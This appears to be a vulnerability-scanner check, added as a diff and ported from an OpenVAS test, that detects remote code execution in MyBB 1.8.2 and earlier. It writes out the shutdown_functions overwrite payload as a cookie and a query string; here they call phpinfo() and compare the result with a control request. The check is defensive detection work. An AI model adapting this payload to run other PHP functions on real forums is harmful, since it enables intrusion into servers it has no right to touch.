@@ -1,0 +1,117 @@
+# MyBB <= 1.8.2 — remote code execution through the shutdown_functions variable overwrite
+#
+# MyBB registers a shutdown function from a global array. Because the request variables can overwrite that array
+# (register_globals style emulation, with the GLOBALS cookie or a query parameter), a request can make MyBB run any
+# PHP function with chosen arguments at the end of the request.
+#
+# Detection (QoD 75, benign): per install folder (web root, /mybb, /forum, /forums), GET the forum index with the
+# cookie "GLOBALS=1; shutdown_functions[0][function]=phpinfo; shutdown_functions[0][arguments][]=-1", and GET
+# index.php?shutdown_functions[0][function]=phpinfo&shutdown_functions[0][arguments][]=-1. Either answer must carry
+# the phpinfo() page title, while the same index request without the parameters must not (rules out servers that
+# always show phpinfo). phpinfo() only prints configuration; nothing is written to the target and the output is not
+# stored.
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_mybb_rce_11_14.nasl (GPL-2.0-only).
+# Improvements over the NVT: the plain-request control, and the query variant is judged on its own response (the NVT
+# tests the first response twice).
+uid: c501b105-0e34-46e7-b270-1c7e1d756afb
+name: "MyBB shutdown_functions variable overwrite remote code execution"
+description: |
+  Detects the remote code execution flaw of MyBB 1.8.2 and earlier, where the shutdown_functions array can be
+  overwritten from the request and MyBB then runs an attacker-chosen PHP function at the end of the request.
+
+  Under the web root and the folders /mybb, /forum and /forums, the check asks the forum index to run phpinfo()
+  through the GLOBALS cookie and through a query parameter, and reports the finding when a reply carries the
+  phpinfo() page title. The same request without the parameters must not return it. phpinfo() is read-only and
+  nothing is written to the target.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [mybb, php, rce, forum]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: false
+    loop:
+      var: dir
+      over: ["", "/mybb", "/forum", "/forums"]
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: init-ck
+    action: set_var
+    var_name: ck
+    var_value: {status: 0, body: ""}
+
+  - id: init-qy
+    action: set_var
+    var_name: qy
+    var_value: {status: 0, body: ""}
+
+  - id: control-request
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: cookie-request
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/"
+    condition: "ctl.status > 0"
+    headers:
+      Cookie: "GLOBALS=1; shutdown_functions[0][function]=phpinfo; shutdown_functions[0][arguments][]=-1"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ck
+
+  - id: query-request
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php?shutdown_functions[0][function]=phpinfo&shutdown_functions[0][arguments][]=-1"
+    condition: "ctl.status > 0"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: qy
+
+  - id: verdict
+    action: script
+    store_as: hit
+    code: |
+      let pi = |s| s.contains("<title>phpinfo()</title>");
+      let cb = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      let kb = if type_of(ck.body) == "string" { ck.body } else { "" };
+      let qb = if type_of(qy.body) == "string" { qy.body } else { "" };
+      ctl.status > 0 && !pi.call(cb) && (pi.call(kb) || pi.call(qb))
+
+  - id: report
+    action: match
+    source: hit
+    pattern: "^true$"
+    condition: "hit"
+    on_match:
+      finding:
+        title: "MyBB shutdown_functions remote code execution"
+        description: "The MyBB forum under {{dir}} on port {{port}} ran phpinfo() when asked to through the shutdown_functions request variable, while the same request without it did not: a request can make MyBB execute chosen PHP functions."
+        remediation: "Upgrade MyBB to a release newer than 1.8.2, which no longer lets request variables overwrite internal arrays."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/ with the shutdown_functions parameters returned the phpinfo() page title on port {{port}}; the plain request did not"
+      stop: true
